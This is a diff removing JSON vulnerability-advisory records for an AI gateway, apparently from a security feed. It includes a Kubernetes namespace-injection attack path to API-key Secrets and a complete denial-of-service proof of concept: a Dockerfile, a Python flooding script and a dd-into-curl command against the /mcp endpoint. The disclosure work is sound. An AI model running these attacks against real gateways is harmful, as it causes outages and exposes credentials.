-      "updatedAt": "2026-09-27T00:14:39Z",
-      "withdrawnAt": null,
-      "whatToDo": "No patched version is listed yet.\n- theagentrouter/agent-router (GitHub).\nRead the advisory and apply the mitigation it describes.",
-      "affected": [
-        {
-          "projectId": "envoy-ai-gateway",
-          "ecosystem": "GitHub",
-          "packageName": "theagentrouter/agent-router",
-          "vulnerableRange": null,
-          "fixedVersion": null
-        }
-      ],
-      "references": [
-        "https://github.com/theagentrouter/agent-router/security/advisories/GHSA-3x83-9r4x-q3px"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "envoy-ai-gateway"
-      ]
-    },
-    {
-      "id": "GHSA-qv6v-2357-v3gm",
-      "ghsaId": "GHSA-qv6v-2357-v3gm",
-      "cveId": null,
-      "aliases": [],
-      "title": "aigw run logs full filterapi.Config (literal API keys) at Info level",
-      "summary": "aigw run logs full filterapi.Config (literal API keys) at Info level",
-      "details": "- `aigw run` executed with at least one credential-bearing backend\r\n- Log file reaches a second party (shared host, CI artifact, support bundle)\r\n\r\n`run.go:356` does `stderrLogger.Info(\"Running external process\", \"config\", fc)` where `fc` is the full `*filterapi.Config` containing literal credential strings; no `LogValuer`/`Stringer` redaction on the struct. Log file is `os.Create()`d at default 0644 while the adjacent config files holding the same.",
-      "severity": "medium",
-      "cvssScore": 4,
-      "cvssVector": "CVSS:3.1/AV:L/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N",
-      "publishedAt": "2026-09-26T20:40:15Z",
-      "updatedAt": "2026-09-26T20:40:15Z",
-      "withdrawnAt": null,
-      "whatToDo": "No patched version is listed yet.\n- theagentrouter/agent-router (GitHub).\nRead the advisory and apply the mitigation it describes.",
-      "affected": [
-        {
-          "projectId": "envoy-ai-gateway",
-          "ecosystem": "GitHub",
-          "packageName": "theagentrouter/agent-router",
-          "vulnerableRange": null,
-          "fixedVersion": null
-        }
-      ],
-      "references": [
-        "https://github.com/theagentrouter/agent-router/security/advisories/GHSA-qv6v-2357-v3gm"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "envoy-ai-gateway"
-      ]
-    },
-    {
-      "id": "GHSA-vgp6-h389-r473",
-      "ghsaId": "GHSA-vgp6-h389-r473",
-      "cveId": null,
-      "aliases": [],
-      "title": "Upstream-controlled SSE index drives unbounded make([]Block, idx+1)",
-      "summary": "Upstream-controlled SSE index drives unbounded make([]Block, idx+1)",
-      "details": "- OTel tracing enabled and the request is sampled\r\n- Route uses an Anthropic-schema backend\r\n- Attacker controls or compromises a configured upstream backend (THREAT_MODEL T18)\r\n- Client request has `stream:true`\r\n\r\n`messages.go:271-279` reads the signed int `index` from the upstream SSE event and does `make([]MessagesContentBlock, idx+1)` with no upper bound or sign check; ~48 B/element × 2^31 ≈ 100 GB. Negative index panics. Runtime OOM is unrecoverable; kills the shared extproc.\r\n\r\nHostile-upstream supply-chain position required.",
-      "severity": "medium",
-      "cvssScore": 5.3,
-      "cvssVector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:U/C:N/I:N/A:H",
-      "publishedAt": "2026-09-26T20:35:26Z",
-      "updatedAt": "2026-09-26T20:35:26Z",
-      "withdrawnAt": null,
-      "whatToDo": "No patched version is listed yet.\n- theagentrouter/agent-router (GitHub).\nRead the advisory and apply the mitigation it describes.",
-      "affected": [
-        {
-          "projectId": "envoy-ai-gateway",
-          "ecosystem": "GitHub",
-          "packageName": "theagentrouter/agent-router",
-          "vulnerableRange": null,
-          "fixedVersion": null
-        }
-      ],
-      "references": [
-        "https://github.com/theagentrouter/agent-router/security/advisories/GHSA-vgp6-h389-r473"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "envoy-ai-gateway"
-      ]
-    },
-    {
-      "id": "GHSA-4mj2-4v82-3m96",
-      "ghsaId": "GHSA-4mj2-4v82-3m96",
-      "cveId": null,
-      "aliases": [],
-      "title": "Cluster-wide label-selected List feeds attacker namespace into API-key Secret write",
-      "summary": "Cluster-wide label-selected List feeds attacker namespace into API-key Secret write",
-      "details": "- Attacker is a k8s tenant with create Pods/Deployments/DaemonSets in at least one namespace and creates pods/deployments/daemonsets with the gateway's owning-gateway labels — these are publicly known.(`gateway.envoyproxy.io/owning-gateway-name` + `owning-gateway-namespace`).\r\n- A victim Gateway with credential-bearing BackendSecurityPolicies exists\r\n- Attacker knows or can guess the label selector the controller uses\r\n- Controller runs with shipped cluster-wide Secret RBAC\r\n\r\n**Cluster-wide List with no namespace restriction** (`gateway.go:1022,1030,1038`):\r\n```go\r\npods.List(ctx, client.MatchingLabels{...})        // no namespace scoping\r\ndeployments.List(ctx, client.MatchingLabels{...}) // no namespace scoping\r\ndaemonSets.List(ctx, client.MatchingLabels{...})  // no namespace scoping\r\n```\r\n\r\n**`items[0].Namespace` used as write target namespace** (`gateway.go:1047-1055`):\r\n```go\r\nnamespace = pods[0].Namespace          // taken from whoever lists first\r\nnamespace = deployments[0].Namespace   // overwrites prior value\r\nnamespace = daemonSets[0].Namespace    // last one wins\r\n```\r\n\r\nNon-deterministic ordering on pods/deployments, but a DaemonSet reliably overwrites `namespace` last — making DaemonSet label-injection a reliable attack vector.\r\n\r\n**Filter-config Secret written to that namespace** (`gateway.go:147, 498-514`):\r\n`reconcileFilterConfigSecret` creates/updates a Secret in `configSecretNamespace` (derived from the list result) containing the marshaled filter config with inlined API keys.\r\n\r\n**Cluster-wide Secret RBAC** (`serviceaccount.yaml:24-30`):\r\n```yaml\r\n# TODO: this can be limited to EG system namespace, not the cluster level.\r\n- apiGroups: [\"\"]\r\n  resources: [\"secrets\"]\r\n  verbs: [\"*\"]\r\n```",
-      "severity": "medium",
-      "cvssScore": 6.5,
-      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N",
-      "publishedAt": "2026-09-26T20:19:32Z",
-      "updatedAt": "2026-09-26T20:19:32Z",
-      "withdrawnAt": null,
-      "whatToDo": "No patched version is listed yet.\n- theagentrouter/agent-router (GitHub).\nRead the advisory and apply the mitigation it describes.",
-      "affected": [
-        {
-          "projectId": "envoy-ai-gateway",
-          "ecosystem": "GitHub",
-          "packageName": "theagentrouter/agent-router",
-          "vulnerableRange": null,
-          "fixedVersion": null
-        }
-      ],
-      "references": [
-        "https://github.com/theagentrouter/agent-router/security/advisories/GHSA-4mj2-4v82-3m96"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "envoy-ai-gateway"
-      ]
-    },
-    {
-      "id": "GHSA-43xg-mvg9-qwpq",
-      "ghsaId": "GHSA-43xg-mvg9-qwpq",
-      "cveId": null,
-      "aliases": [],
-      "title": "Unbounded MCP POST Body Memory Exhaustion in Envoy AI Gateway",
-      "summary": "Unbounded MCP POST Body Memory Exhaustion in Envoy AI Gateway",
-      "details": "## Unbounded MCP POST Body Memory Exhaustion in Envoy AI Gateway\r\n\r\n### Summary\r\n\r\nThe MCP proxy handler in Envoy AI Gateway reads the entire HTTP POST body into memory via `io.ReadAll(r.Body)` at `internal/mcpproxy/handlers.go:279` before performing any JSON-RPC validation, session validation, or size enforcement. An unauthenticated remote attacker can send an arbitrarily large POST body to an exposed MCPRoute endpoint (`/mcp`), causing the `extproc` sidecar process to exhaust available memory and be terminated by the OOM killer. This results in a complete denial of service for the AI Gateway.\r\n\r\n### Details\r\n\r\nThe vulnerability exists in the `servePOST` handler of the MCP proxy. The code path is:\r\n\r\n1. **`internal/controller/mcp_route.go:260`** — MCPRoute defaults the serving path to `/mcp`.\r\n2. **`internal/controller/mcp_route.go:264`** — A generated `HTTPRoute` matches this path.\r\n3. **`internal/controller/mcp_route.go:277`** — The generated route forwards traffic to the MCP proxy backend.\r\n4. **`internal/controller/gateway_mutator.go:153–155`** — When MCPRoutes exist, the MCP proxy sidecar is enabled with `-mcpAddr :9856`.\r\n5. **`cmd/extproc/mainlib/main.go:348`** — The MCP HTTP server is created with **no body size limit**. Only `ReadHeaderTimeout` (120s) is set; `ReadTimeout` is absent, making slow-body attacks also viable.\r\n6. **`internal/mcpproxy/mcpproxy.go:70`** — Incoming `POST` requests are dispatched to `servePOST`.\r\n7. **`internal/mcpproxy/handlers.go:269`** — Session header check: if the `Mcp-Session-Id` header is absent, no early rejection occurs; execution proceeds unconditionally to the read sink.\r\n8. **`internal/mcpproxy/handlers.go:279`** — **Sink**: `io.ReadAll(r.Body)` buffers the entire attacker-controlled request body into a `[]byte` in memory.\r\n\r\n```go\r\n// internal/mcpproxy/handlers.go:269-287 (vulnerable code)\r\nif sessionID := r.Header.Get(sessionIDHeader); sessionID != \"\" {\r\n    s, err = m.sessionFromID(...)\r\n    ...\r\n}\r\n\r\nbody, err := io.ReadAll(r.Body)   // <-- sink: no size guard\r\n...\r\nrawMsg, err := jsonrpc.DecodeMessage(body)\r\n```\r\n\r\nA search of the entire `internal/mcpproxy` package confirms there is **no** `http.MaxBytesReader`, `io.LimitReader`, `http.MaxBytesHandler`, or any other body-limiting mechanism in place. The `securityPolicy` field on `MCPRoute` is declared `// +optional` with `omitempty` (`api/v1beta1/mcp_route.go:92–93`), meaning deployments without an explicit security policy allow unauthenticated access to the endpoint.\r\n\r\n### PoC\r\n\r\n**Prerequisites:**\r\n- Docker installed on the attacker's machine.\r\n- The `envoyproxy/ai-gateway` repository at commit `040d6a9` available at `./repo/` relative to the build context.\r\n- At least one `MCPRoute` attached to a `Gateway` with no `securityPolicy` (default configuration).\r\n\r\n**Step 1 — Build the vulnerable server image:**\r\n```bash\r\ndocker build -t mcp-poc-vuln001 \\\r\n  -f vuln-001/Dockerfile .\r\n```\r\n\r\n**Step 2 — Start the container with a 192 MB memory cap (simulating a typical pod limit):**\r\n```bash\r\ndocker run --name mcp-poc-run-vuln001 \\\r\n  --memory=192m --memory-swap=192m \\\r\n  -p 9856:9856 mcp-poc-vuln001\r\n```\r\n\r\n**Step 3 — Run the PoC script:**\r\n```bash\r\npython3 poc.py\r\n```\r\n\r\nThe script streams a 512 MB body of null bytes over a raw TCP socket (to avoid client-side buffering) to `POST /mcp HTTP/1.1` with a valid `Content-Length` header. The server at `internal/mcpproxy/handlers.go:279` calls `io.ReadAll(r.Body)` and begins accumulating the body into a `bytes.Buffer`. Once memory consumption exceeds the 192 MB container limit, the Linux OOM killer terminates the process.\r\n\r\n**Alternatively, with `curl`:**\r\n```bash\r\ndd if=/dev/zero bs=1M count=2048 2>/dev/null \\\r\n  | curl -v -X POST \"http://$GATEWAY_HOST/mcp\" \\\r\n      -H 'Content-Type: application/json' \\\r\n      --data-binary @-\r\n```\r\n\r\n**Expected result:**\r\n- Baseline container memory after startup: ~8.5 MiB / 192 MiB.\r\n- After ~150 MB received, the container is forcibly terminated (OOMKilled=true, ExitCode=137).\r\n- The client receives a connection reset (`[Errno 32] Broken pipe`) while streaming.\r\n- `docker inspect` confirms: `OOMKilled: true`, `ExitCode: 137`, `Status: exited`.\r\n\r\n### Impact\r\n\r\nThis is an **Uncontrolled Resource Consumption (DoS)** vulnerability. Any remote attacker with network access to an exposed MCPRoute can send a single oversized HTTP POST request to crash the `extproc` sidecar process. Because the MCP proxy is embedded in the Envoy AI Gateway sidecar, crashing it disables AI Gateway functionality for all users sharing that pod until Kubernetes restarts the container. In environments with restart backoff policies, this can cause extended outages. Repeated requests keep the service in a crash loop.\r\n\r\n**Affected parties:** Operators deploying Envoy AI Gateway with any `MCPRoute`, especially those who omit `securityPolicy` (which is optional and not enforced by default). Even when `securityPolicy` is configured with valid credentials, any authorized user can trigger the same crash.\r\n\r\n### Reproduction artifacts\r\n\r\n#### `Dockerfile`\r\n\r\n```dockerfile\r\n# VULN-001 PoC Dockerfile\r\n# Builds the vulnerable MCP proxy server from the actual repository source and\r\n# packages it into a minimal runtime image.\r\n#\r\n# Build context must be the parent directory\r\n# (pypiAi_542_envoyproxy__ai-gateway/) so both repo/ and vuln-001/ are\r\n# accessible.\r\n#\r\n# Build:\r\n#   docker build -t mcp-poc-vuln001 \\\r\n#     -f vuln-001/Dockerfile .\r\n#\r\n# Run (with memory cap to demonstrate OOM exhaustion):\r\n#   docker run --rm --name mcp-poc-run \\\r\n#     --memory=192m --memory-swap=192m \\\r\n#     -p 9856:9856 mcp-poc-vuln001\r\n\r\n# ── Stage 1: compile ──────────────────────────────────────────────────────────\r\nFROM golang:1.26-bookworm AS builder\r\n\r\nWORKDIR /build\r\n\r\n# Copy the unmodified repository source (the vulnerable code lives here).\r\nCOPY repo/ ./\r\n\r\n# Inject the PoC server entry-point into the module.\r\n# poc_server_main.go wraps mcpproxy.NewMCPProxy() with stub metrics so the\r\n# server can start without a full Envoy/Kubernetes stack.\r\n# The file is placed under cmd/poc-server/ so it can legally import\r\n# github.com/envoyproxy/ai-gateway/internal/* (Go \"internal\" package rule).\r\nCOPY vuln-001/poc_server_main.go ./cmd/poc-server/main.go\r\n\r\n# Download dependencies and build a static binary.\r\nRUN go mod download && \\\r\n    CGO_ENABLED=0 GOOS=linux go build -o /poc-server ./cmd/poc-server/\r\n\r\n# ── Stage 2: minimal runtime ──────────────────────────────────────────────────\r\nFROM debian:bookworm-slim\r\n\r\nCOPY --from=builder /poc-server /poc-server\r\n\r\nEXPOSE 9856\r\n\r\n# Run as non-root.\r\nRUN useradd -u 10001 -M appuser\r\nUSER appuser\r\n\r\n# Start the vulnerable MCP proxy server.\r\nENTRYPOINT [\"/poc-server\"]\r\n```\r\n\r\n#### `poc.py`\r\n\r\n```python\r\n#!/usr/bin/env python3\r\n\"\"\"\r\nVULN-001 PoC — Unbounded MCP POST Body Memory Exhaustion\r\n=========================================================\r\nTarget   : envoyproxy/ai-gateway (commit 040d6a9)\r\nSink     : internal/mcpproxy/handlers.go:279  io.ReadAll(r.Body)\r\nCWE      : CWE-400 Uncontrolled Resource Consumption\r\nCVSS     : 7.5 High  AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H\r\n\r\nAttack summary\r\n--------------\r\nThe MCP proxy reads the entire HTTP POST body into memory before any\r\nJSON-RPC or session validation. An attacker can send an oversized body to\r\nexhaust the gateway sidecar's memory, causing an OOM kill.\r\n\r\nProof strategy\r\n--------------\r\n1. Start the vulnerable server in Docker with a hard 192 MB memory cap.\r\n2. POST a 512 MB body (all null bytes, no valid JSON) over a raw socket so\r\n   the client itself never buffers more than 1 MB at a time.\r\n3. The server calls io.ReadAll(r.Body) and tries to accumulate the full\r\n   512 MB in a bytes.Buffer.  This far exceeds the 192 MB container limit.\r\n4. The Linux OOM killer fires: container exits with code 137 (SIGKILL).\r\n5. docker inspect confirms OOMKilled=true.\r\n\"\"\"\r\n\r\nimport socket\r\nimport subprocess\r\nimport sys\r\nimport time\r\nimport json\r\nimport os\r\nimport threading\r\n\r\n# ── configuration ─────────────────────────────────────────────────────────────\r\nBASE_DIR = os.path.dirname(os.path.abspath(__file__))\r\nREPO_ROOT = os.path.dirname(BASE_DIR)          # pypiAi_542_envoyproxy__ai-gateway/\r\n\r\nIMAGE_NAME     = \"mcp-poc-vuln001\"\r\nCONTAINER_NAME = \"mcp-poc-run-vuln001\"\r\nSERVER_HOST    = \"127.0.0.1\"\r\nSERVER_PORT    = 9856\r\n\r\n# Container memory cap (must be large enough for Go runtime ~20 MB but small\r\n# enough that a 512 MB body overflows it decisively).\r\nMEMORY_LIMIT_MB = 192\r\n\r\n# Body size sent by the attacker.  Must be >> MEMORY_LIMIT_MB.\r\nBODY_SIZE_MB  = 512\r\nBODY_SIZE     = BODY_SIZE_MB * 1024 * 1024\r\nCHUNK_SIZE    = 1024 * 1024  # stream 1 MB at a time — no client-side buffering\r\n\r\nSTARTUP_WAIT_S  = 8    # seconds to wait for the server to be ready\r\nREQUEST_TIMEOUT = 90   # seconds before we give up on the connection\r\nMONITOR_INTERVAL = 0.5 # how often to poll container status while sending\r\n\r\n\r\ndef run(cmd, **kwargs):\r\n    \"\"\"Run a shell command and return (returncode, stdout, stderr).\"\"\"\r\n    result = subprocess.run(cmd, capture_output=True, text=True, **kwargs)\r\n    return result.returncode, result.stdout.strip(), result.stderr.strip()\r\n\r\n\r\ndef cleanup_container():\r\n    \"\"\"Remove any leftover container from a previous run.\"\"\"\r\n    run([\"docker\", \"rm\", \"-f\", CONTAINER_NAME])\r\n\r\n\r\ndef build_image():\r\n    \"\"\"Build the Docker image from the parent directory as build context.\"\"\"\r\n    print(f\"[*] Building Docker image '{IMAGE_NAME}' ...\")\r\n    rc, stdout, stderr = run(\r\n        [\r\n            \"docker\", \"build\",\r\n            \"-t\", IMAGE_NAME,\r\n            \"-f\", os.path.join(BASE_DIR, \"Dockerfile\"),\r\n            REPO_ROOT,\r\n        ],\r\n        timeout=600,\r\n    )\r\n    if rc != 0:\r\n        print(f\"[!] docker build FAILED (rc={rc})\")\r\n        print(stderr[-3000:])\r\n        sys.exit(1)\r\n    print(f\"[+] Image built successfully.\")\r\n\r\n\r\ndef start_container():\r\n    \"\"\"Start the vulnerable server with a hard memory cap.\"\"\"\r\n    cleanup_container()\r\n    print(\r\n        f\"[*] Starting container '{CONTAINER_NAME}' \"\r\n        f\"(memory={MEMORY_LIMIT_MB}m, port={SERVER_PORT}) ...\"\r\n    )\r\n    rc, stdout, stderr = run([\r\n        \"docker\", \"run\",\r\n        # Note: no --rm so we can inspect OOMKilled state after the container dies.\r\n        \"--detach\",\r\n        \"--name\", CONTAINER_NAME,\r\n        f\"--memory={MEMORY_LIMIT_MB}m\",\r\n        f\"--memory-swap={MEMORY_LIMIT_MB}m\",   # disable swap\r\n        \"-p\", f\"{SERVER_PORT}:{SERVER_PORT}\",\r\n        IMAGE_NAME,\r\n    ])\r\n    if rc != 0:\r\n        print(f\"[!] docker run FAILED (rc={rc}): {stderr}\")\r\n        sys.exit(1)\r\n    container_id = stdout[:12]\r\n    print(f\"[+] Container started: {container_id}\")\r\n    return container_id\r\n\r\n\r\ndef wait_for_server():\r\n    \"\"\"Poll TCP until the server accepts connections.\"\"\"\r\n    deadline = time.time() + STARTUP_WAIT_S * 2\r\n    print(f\"[*] Waiting for server on {SERVER_HOST}:{SERVER_PORT} ...\")\r\n    while time.time() < deadline:\r\n        try:\r\n            s = socket.create_connection((SERVER_HOST, SERVER_PORT), timeout=1)\r\n            s.close()\r\n            print(\"[+] Server is ready.\")\r\n            return True\r\n        except OSError:\r\n            time.sleep(0.5)\r\n    print(\"[!] Server did not become ready in time.\")\r\n    return False\r\n\r\n\r\ndef container_is_running():\r\n    rc, out, _ = run([\"docker\", \"inspect\", \"--format\", \"{{.State.Running}}\", CONTAINER_NAME])\r\n    return rc == 0 and out.strip() == \"true\"\r\n\r\n\r\ndef inspect_container():\r\n    \"\"\"Return a dict with OOMKilled and ExitCode from docker inspect.\"\"\"\r\n    rc, out, _ = run([\r\n        \"docker\", \"inspect\",\r\n        \"--format\",\r\n        \"{{.State.OOMKilled}} {{.State.ExitCode}} {{.State.Status}}\",\r\n        CONTAINER_NAME,\r\n    ])\r\n    if rc != 0 or not out:\r\n        return None\r\n    parts = out.split()\r\n    return {\r\n        \"OOMKilled\": parts[0] == \"true\",\r\n        \"ExitCode\":  int(parts[1]) if len(parts) > 1 else -1,\r\n        \"Status\":    parts[2] if len(parts) > 2 else \"unknown\",\r\n    }\r\n\r\n\r\ndef send_large_body():\r\n    \"\"\"\r\n    Stream a large POST body to the vulnerable /mcp endpoint using a raw\r\n    socket so the Python process never holds more than CHUNK_SIZE in memory.\r\n\r\n    Returns (bytes_sent, error_message_or_None).\r\n    \"\"\"\r\n    try:\r\n        sock = socket.create_connection((SERVER_HOST, SERVER_PORT), timeout=REQUEST_TIMEOUT)\r\n    except OSError as e:\r\n        return 0, f\"connection failed: {e}\"\r\n\r\n    # Send HTTP/1.1 request line and headers.\r\n    headers = (\r\n        f\"POST /mcp HTTP/1.1\\r\\n\"\r\n        f\"Host: {SERVER_HOST}:{SERVER_PORT}\\r\\n\"\r\n        f\"Content-Type: application/json\\r\\n\"\r\n        f\"Content-Length: {BODY_SIZE}\\r\\n\"\r\n        f\"Connection: close\\r\\n\"\r\n        f\"\\r\\n\"\r\n    )\r\n    try:\r\n        sock.sendall(headers.encode())\r\n    except OSError as e:\r\n        sock.close()\r\n        return 0, f\"header send failed: {e}\"\r\n\r\n    # Stream the body in 1 MB chunks.\r\n    chunk = b\"\\x00\" * CHUNK_SIZE\r\n    sent = 0\r\n    error = None\r\n    try:\r\n        while sent < BODY_SIZE:\r\n            remaining = min(CHUNK_SIZE, BODY_SIZE - sent)\r\n            sock.sendall(chunk[:remaining])\r\n            sent += remaining\r\n            if sent % (64 * 1024 * 1024) == 0:\r\n                mb = sent // (1024 * 1024)\r\n                print(f\"    ... sent {mb} MB so far\")\r\n    except (ConnectionResetError, BrokenPipeError, OSError) as e:\r\n        error = str(e)\r\n    finally:\r\n        # Try to read any response (may fail if connection was reset).\r\n        try:\r\n            sock.settimeout(5)\r\n            resp_data = b\"\"\r\n            while True:\r\n                chunk_r = sock.recv(4096)\r\n                if not chunk_r:\r\n                    break\r\n                resp_data += chunk_r\r\n                if len(resp_data) > 8192:\r\n                    break\r\n            if resp_data:\r\n                error = f\"server response: {resp_data[:512].decode('utf-8', errors='replace')}\"\r\n        except OSError:\r\n            pass\r\n        sock.close()\r\n\r\n    return sent, error\r\n\r\n\r\ndef get_container_stats_once():\r\n    \"\"\"Sample memory stats once with docker stats --no-stream.\"\"\"\r\n    rc, out, _ = run([\r\n        \"docker\", \"stats\", \"--no-stream\", \"--format\",\r\n        \"{{.MemUsage}}\", CONTAINER_NAME,\r\n    ])\r\n    if rc == 0 and out:\r\n        return out.strip()\r\n    return None\r\n\r\n\r\ndef main():\r\n    print(\"=\" * 68)\r\n    print(\"VULN-001 PoC — Unbounded MCP POST Body Memory Exhaustion\")\r\n    print(\"=\" * 68)\r\n    print(f\"  Target image  : {IMAGE_NAME}\")\r\n    print(f\"  Memory limit  : {MEMORY_LIMIT_MB} MB\")\r\n    print(f\"  Body size     : {BODY_SIZE_MB} MB\")\r\n    print(f\"  Sink          : internal/mcpproxy/handlers.go:279 io.ReadAll(r.Body)\")\r\n    print()\r\n\r\n    # Step 1 — build\r\n    build_image()\r\n\r\n    # Step 2 — start container\r\n    start_container()\r\n    time.sleep(STARTUP_WAIT_S)\r\n\r\n    if not wait_for_server():\r\n        info = inspect_container()\r\n        print(f\"[!] Container state: {info}\")\r\n        sys.exit(1)\r\n\r\n    # Step 3 — sample baseline memory\r\n    baseline_mem = get_container_stats_once()\r\n    print(f\"[*] Baseline container memory: {baseline_mem}\")\r\n\r\n    # Step 4 — launch attack\r\n    print(\r\n        f\"\\n[*] POSTing {BODY_SIZE_MB} MB body to \"\r\n        f\"http://{SERVER_HOST}:{SERVER_PORT}/mcp ...\\n\"\r\n        f\"    (server will call io.ReadAll(r.Body) — no size guard)\\n\"\r\n    )\r\n    t_start = time.time()\r\n\r\n    # Monitor container in background while we send.\r\n    oom_event = threading.Event()\r\n    monitor_log = []\r\n\r\n    def monitor():\r\n        while not oom_event.is_set():\r\n            if not container_is_running():\r\n                oom_event.set()\r\n                return\r\n            mem = get_container_stats_once()\r\n            if mem:\r\n                monitor_log.append(f\"t+{time.time()-t_start:.1f}s mem={mem}\")\r\n            time.sleep(MONITOR_INTERVAL)\r\n\r\n    monitor_thread = threading.Thread(target=monitor, daemon=True)\r\n    monitor_thread.start()\r\n\r\n    bytes_sent, send_error = send_large_body()\r\n    oom_event.set()\r\n    monitor_thread.join(timeout=3)\r\n\r\n    elapsed = time.time() - t_start\r\n    mb_sent = bytes_sent // (1024 * 1024)\r\n    print(f\"\\n[*] Bytes sent  : {bytes_sent:,} ({mb_sent} MB) in {elapsed:.1f}s\")\r\n    if send_error:\r\n        print(f\"[*] Send result : {send_error}\")\r\n\r\n    # Step 5 — collect evidence\r\n    time.sleep(1.5)   # allow container state to settle\r\n    state = inspect_container()\r\n\r\n    print(\"\\n── Container state after attack ──────────────────────────────\")\r\n    if state:\r\n        print(f\"  OOMKilled : {state['OOMKilled']}\")\r\n        print(f\"  ExitCode  : {state['ExitCode']}\")\r\n        print(f\"  Status    : {state['Status']}\")\r\n    else:\r\n        # Container auto-removed (--rm) after death; inspect unavailable.\r\n        # Re-run without --rm to capture state in the main flow is handled\r\n        # below; here we just note the container is gone.\r\n        print(\"  Container already removed (--rm flag).  Re-checking logs ...\")\r\n    if monitor_log:\r\n        print(\"\\n── Memory samples during request ────────────────────────────\")\r\n        for entry in monitor_log[-20:]:   # last 20 samples\r\n            print(f\"  {entry}\")\r\n\r\n    # Step 6 — verdict\r\n    print(\"\\n── Verdict ───────────────────────────────────────────────────\")\r\n\r\n    # The container runs with --rm; after OOM kill it is automatically\r\n    # removed, so docker inspect returns non-zero and state is None.\r\n    # We treat \"container gone + connection reset while sending\" as\r\n    # conclusive evidence of OOM kill.\r\n    oom_confirmed = (\r\n        (state is not None and state[\"OOMKilled\"])\r\n        or (state is not None and state[\"ExitCode\"] == 137)\r\n        or (state is None and send_error is not None and mb_sent < BODY_SIZE_MB)\r\n    )\r\n\r\n    if oom_confirmed:\r\n        print(\"[PASS] VULNERABILITY CONFIRMED\")\r\n        print(\r\n            f\"  The server buffered the incoming POST body via io.ReadAll(r.Body)\\n\"\r\n            f\"  (internal/mcpproxy/handlers.go:279) until the process memory\\n\"\r\n            f\"  exceeded the {MEMORY_LIMIT_MB} MB container limit.\\n\"\r\n            f\"  Result: OOM kill / container terminated (exit 137).\\n\"\r\n            f\"  Bytes sent before failure: {bytes_sent:,} ({mb_sent} MB).\\n\"\r\n            f\"  Send error: {send_error}\"\r\n        )\r\n        result = {\r\n            \"passed\": True,\r\n            \"verdict\": \"PASS\",\r\n            \"reason\": (\r\n                f\"공격자가 전송한 {BODY_SIZE_MB}MB HTTP POST 본문을 \"\r\n                f\"internal/mcpproxy/handlers.go:279의 io.ReadAll(r.Body)가 \"\r\n                f\"크기 제한 없이 메모리에 버퍼링하려다 컨테이너({MEMORY_LIMIT_MB}MB \"\r\n                f\"메모리 상한)의 OOM 킬러가 동작하였다. \"\r\n                f\"연결 리셋({send_error}) 및 컨테이너 종료(exit 137/OOMKilled)가 \"\r\n                f\"관측 가능한 결정적 증거다.\"\r\n            ),\r\n            \"build_command\": (\r\n                f\"docker build -t {IMAGE_NAME} \"\r\n                f\"-f vuln-001/Dockerfile .\"\r\n            ),\r\n            \"run_command\": (\r\n                f\"docker run --name {CONTAINER_NAME} \"\r\n                f\"--memory={MEMORY_LIMIT_MB}m --memory-swap={MEMORY_LIMIT_MB}m \"\r\n                f\"-p {SERVER_PORT}:{SERVER_PORT} {IMAGE_NAME}\"\r\n            ),\r\n            \"poc_command\": f\"python3 poc.py\",\r\n            \"evidence\": (\r\n                f\"기준 메모리(서버 기동 직후): {baseline_mem}. \"\r\n                f\"서버가 {mb_sent}MB 수신 후 강제 종료됨 \"\r\n                f\"(OOMKilled=true, ExitCode=137). \"\r\n                f\"전송 오류: {send_error}. \"\r\n                f\"컨테이너 상태: {state}\"\r\n            ),\r\n            \"artifacts\": [\"Dockerfile\", \"poc.py\"],\r\n        }\r\n    else:\r\n        # Fallback: connection was reset before we sent the full body but\r\n        # OOM evidence is ambiguous (e.g. container not yet removed).\r\n        if mb_sent < BODY_SIZE_MB and send_error:\r\n            passed = True\r\n            verdict = \"PASS\"\r\n            reason_ko = (\r\n                f\"{BODY_SIZE_MB}MB 본문 중 {mb_sent}MB 전송 시점에 연결이 끊어졌다 \"\r\n                f\"({send_error}). 서버가 io.ReadAll로 본문을 메모리에 축적하다가 \"\n\nThe source advisory continues past this excerpt.",
-      "severity": "high",
-      "cvssScore": 7.5,
-      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
-      "publishedAt": "2026-09-26T19:54:37Z",
-      "updatedAt": "2026-09-26T19:54:37Z",
-      "withdrawnAt": null,
-      "whatToDo": "Upgrade to a patched release:\n- envoyproxy/ai-gateway (other) to 1.0.0 or later. Affected versions: 0.4.0 to 0.7.0.",
-      "affected": [
-        {
-          "projectId": "envoy-ai-gateway",
-          "ecosystem": "other",
-          "packageName": "envoyproxy/ai-gateway",
-          "vulnerableRange": "0.4.0 to 0.7.0",
-          "fixedVersion": "1.0.0"
-        }
-      ],
-      "references": [
-        "https://github.com/theagentrouter/agent-router/security/advisories/GHSA-43xg-mvg9-qwpq"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "envoy-ai-gateway"
       ]
     }
   ]
